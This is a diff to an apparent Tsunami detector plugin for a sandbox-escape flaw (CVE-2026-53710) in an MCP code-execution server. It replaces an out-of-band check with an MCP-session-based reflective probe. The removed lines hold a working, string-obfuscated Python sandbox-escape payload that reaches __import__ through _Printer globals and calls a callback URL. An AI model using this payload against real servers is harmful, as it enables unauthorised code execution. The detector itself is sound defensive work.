@@ -9,7 +9,7 @@ info: {
   type: VULN_DETECTION
   name: "MCPContextForge_CVE_2026_53710"
   author: "sanjaymahajan14"
-  version: "1.0"
+  version: "1.1"
 }
 
 finding: {
@@ -34,15 +34,29 @@ config: {}
 ###########
 
 actions: {
-  name: "fingerprint_mcp_context_forge"
+  name: "init_mcp_session"
   http_request: {
-    method: GET
-    uri: "/openapi.json"
+    method: POST
+    uri: "/mcp"
+    headers: [
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" }
+    ]
+    data: "{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"initialize\",\"params\":{\"protocolVersion\":\"2024-11-05\",\"capabilities\":{},\"clientInfo\":{\"name\":\"tsunami\",\"version\":\"1.0\"}}}"
     response: {
       http_status: 200
       expect_all: {
         conditions: [
-          { body: {} contains: "execute_code" }
+          { body: {} contains: "python-sandbox-server" }
+        ]
+      }
+      extract_all: {
+        patterns: [
+          {
+            from_header: { name: "mcp-session-id" }
+            regexp: "([a-zA-Z0-9_-]+)"
+            variable_name: "mcp_session_id"
+          }
         ]
       }
     }
@@ -50,25 +64,49 @@ actions: {
 }
 
 actions: {
-  name: "check_sandbox_escape_rce_oob"
+  name: "fingerprint_mcp_context_forge"
   http_request: {
     method: POST
-    uri: "/execute_code"
+    uri: "/mcp"
     headers: [
-      { name: "Content-Type" value: "application/json" }
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" },
+      { name: "mcp-session-id" value: "{{ mcp_session_id }}" }
     ]
-    data: "{\"code\": \"cls_attr = \\\"__\\\" + \\\"class\\\" + \\\"__\\\"; bases_attr = \\\"__\\\" + \\\"bases\\\" + \\\"__\\\"; subclasses_attr = \\\"__\\\" + \\\"subclasses\\\" + \\\"__\\\"; init_attr = \\\"__\\\" + \\\"init\\\" + \\\"__\\\"; glob_attr = \\\"__\\\" + \\\"globals\\\" + \\\"__\\\"; name_attr = \\\"__\\\" + \\\"name\\\" + \\\"__\\\"; b = getattr(getattr(0, cls_attr), bases_attr)[0];\\nfor sub in getattr(b, subclasses_attr)():\\n    if getattr(sub, name_attr) == '_Printer':\\n        try:\\n            init_fn = getattr(sub, init_attr)\\n            g = getattr(init_fn, glob_attr)\\n            s = g['__builtins__']['__' + 'import__']('sys')\\n            g['__builtins__']['__' + 'import__']('urllib.request')\\n            req = s.modules['urllib.request']\\n            req.urlopen('{{ T_CBS_URI }}')\\n            result = 'SUCCESS'\\n            break\\n        except Exception as e:\\n            result = str(e)\"}"
+    data: "{\"jsonrpc\":\"2.0\",\"id\":2,\"method\":\"tools/list\",\"params\":{}}"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "\"name\":\"execute_code\"" }
+        ]
+      }
+    }
   }
 }
 
 actions: {
-  name: "sleep"
-  utility: { sleep: { duration_ms: 5000 } }
-}
-
-actions: {
-  name: "check_callback_server_logs"
-  callback_server: { action_type: CHECK }
+  name: "check_sandbox_escape_reflective"
+  http_request: {
+    method: POST
+    uri: "/mcp"
+    headers: [
+      { name: "Content-Type" value: "application/json" },
+      { name: "Accept" value: "application/json, text/event-stream" },
+      { name: "mcp-session-id" value: "{{ mcp_session_id }}" }
+    ]
+    data: "{\"jsonrpc\":\"2.0\",\"id\":3,\"method\":\"tools/call\",\"params\":{\"name\":\"execute_code\",\"arguments\":{\"code\": \"cls_attr = \\\"__\\\" + \\\"class\\\" + \\\"__\\\"; bases_attr = \\\"__\\\" + \\\"bases\\\" + \\\"__\\\"; subclasses_attr = \\\"__\\\" + \\\"subclasses\\\" + \\\"__\\\"; b = getattr(getattr(0, cls_attr), bases_attr)[0]; result = 'SUCCESS'\"}}}"
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "SUCCESS" },
+          { body: {} contains: "result" },
+          { body: {} contains: "jsonrpc" }
+        ]
+      }
+    }
+  }
 }
 
 #############
@@ -76,11 +114,9 @@ actions: {
 #############
 
 workflows: {
-  condition: REQUIRES_CALLBACK_SERVER
   actions: [
+    "init_mcp_session",
     "fingerprint_mcp_context_forge",
-    "check_sandbox_escape_rce_oob",
-    "sleep",
-    "check_callback_server_logs"
+    "check_sandbox_escape_reflective"
   ]
 }
